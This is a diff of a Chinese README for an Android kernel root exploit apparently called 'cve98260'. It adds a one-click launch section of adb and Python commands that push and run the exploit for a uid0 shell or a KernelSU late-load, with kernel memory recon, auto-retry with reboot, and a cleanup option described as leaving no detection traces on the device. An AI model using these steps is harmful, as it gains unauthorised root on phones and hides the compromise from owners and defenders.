@@ -81,6 +81,64 @@ Enforcing
 
 ---
 
+## 一键启动
+
+### sh 版（设备侧，最短路径）
+
+```sh
+adb push timer cve98260.sh /data/local/tmp/
+adb shell 'cd /data/local/tmp && chmod 755 timer cve98260.sh && sh cve98260.sh root'
+```
+
+`fake`（KernelSU late-load）：
+
+```sh
+adb shell 'cd /data/local/tmp && sh cve98260.sh fake'
+```
+
+跑完手动清场：
+
+```sh
+adb shell 'rm -f /data/local/tmp/{timer,cve98260.sh,ksu_stage.sh,cve98260.log,cve98260.run.log}'
+```
+
+### py 版（主机侧，自动推 + 自动清 + 自动重试）
+
+```powershell
+python cve98260.py root
+python cve98260.py fake
+python cve98260.py fake --retry 3 --reboot-on-fail --clean
+```
+
+`--clean` 会在结束时删掉推上去的 `timer`、`cve98260.sh`、`ksu_stage.sh` 与日志
+（连跑时每轮失败重启前也会清一次），设备上不留检测特征。
+
+### 常用参数
+
+| 参数 | 说明 |
+|---|---|
+| `--serial S` | 指定设备（USB 序列号或 `IP:5555`） |
+| `--adb PATH` | 指定 adb（缺省自动找 PATH / ANDROID_HOME / platform-tools） |
+| `--retry N` | 整轮重试次数（默认 1） |
+| `--reboot-on-fail` | 输了自动 `reboot` + 等 `boot_completed` + 重来 |
+| `--clean` | 结束（含每轮失败）后删除推送的文件与日志 |
+| `--timeout S` | 单轮上限（默认 1800 s） |
+| `--dry-run` | 只做 preflight，不推送不执行 |
+
+多设备时弹出方向键选择器（`↑/↓` 或 `k/j`，`Enter` 确认，`q` 退出）；非 TTY 退化为编号选择。
+
+### 只读侦察（不写内核内存，可反复跑）
+
+```sh
+adb push recon /data/local/tmp/recon
+adb shell /data/local/tmp/recon probe
+adb shell /data/local/tmp/recon ids
+adb shell /data/local/tmp/recon leak 8
+adb shell /data/local/tmp/recon prep 4096 20000
+```
+
+---
+
 ## 仓库结构
 
 ```
@@ -139,38 +197,7 @@ proof/proof.png     目标状态参考（LKM 越狱模式）
 
 ## 使用
 
-### 主机侧
-
-```bash
-python cve98260.py --list                 # 设备列表
-python cve98260.py root                   # 默认：一次性 uid0（打印 ROOT_SHELL_OK）
-python cve98260.py leak                   # 只泄漏（等价 timer leak）
-python cve98260.py fake                   # KernelSU late-load（概率性）
-python cve98260.py fake --retry 3 --reboot-on-fail   # 撞不上就自动重启重试
-```
-
-多设备时弹出方向键选择器（`↑/↓` 或 `k/j`，`Enter` 确认，`q` 退出）；非 TTY 退化为编号选择。
-
-### 设备侧
-
-```sh
-adb push timer /data/local/tmp/timer
-adb push cve98260.sh /data/local/tmp/cve98260.sh
-adb shell chmod 755 /data/local/tmp/timer /data/local/tmp/cve98260.sh
-
-adb shell sh /data/local/tmp/cve98260.sh root     # 一次性 uid0
-adb shell sh /data/local/tmp/cve98260.sh fake     # LKM
-```
-
-只读侦察：
-
-```sh
-adb push recon /data/local/tmp/recon
-adb shell /data/local/tmp/recon probe
-adb shell /data/local/tmp/recon ids
-adb shell /data/local/tmp/recon leak 8
-adb shell /data/local/tmp/recon prep 4096 20000
-```
+见上方 **一键启动**。补充：`python cve98260.py --list` 列出设备，`--dry-run` 只做 preflight。
 
 ---
 
